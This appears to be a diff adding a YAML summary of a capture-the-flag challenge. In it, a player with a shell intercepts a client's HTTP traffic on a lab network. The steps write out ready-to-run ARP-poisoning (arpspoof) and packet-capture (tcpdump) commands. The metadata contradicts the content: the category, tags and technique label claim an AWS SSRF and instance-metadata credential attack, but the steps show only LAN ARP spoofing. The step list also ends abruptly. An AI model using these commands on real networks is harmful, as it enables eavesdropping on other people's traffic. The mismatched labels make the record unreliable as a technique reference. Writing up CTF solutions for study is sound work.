@@ -1,0 +1,26 @@
+challenge_name: devsecoops_Hiding in your WiFi
+category: cloud
+year: 2026
+event: Nullcon HackIM / NNS CTF
+tags:
+- cloud
+- aws
+- ssrf
+- imds
+- metadata
+- credentials
+summary: Reusable technical pattern distilled from devsecoops_Hiding in your WiFi
+challenge_steps:
+- Remote service provides an interactive TLS bash shell as user `player` on `10.10.10.66`.
+- Network contains a web server at `10.10.10.10` and a client at `10.10.10.20` periodically
+  requesting `/flag.txt`.
+- '`cat /proc/sys/net/ipv4/ip_forward` confirmed kernel packet forwarding was enabled
+  (`1`).'
+- 'Executed bidirectional ARP poisoning between client and server:'
+- '`arpspoof -i eth0 -t 10.10.10.20 -r 10.10.10.10 &`'
+- 'Captured plaintext HTTP traffic using:'
+- '`tcpdump -i eth0 -A -n -s 0 -c 40`'
+- 'Intercepted HTTP 200 response from `10.10.10.10` to `10.10.10.20` containing the
+  flag:'
+techniques_used:
+- cloud.aws.metadata-imds-wifi-ssrf
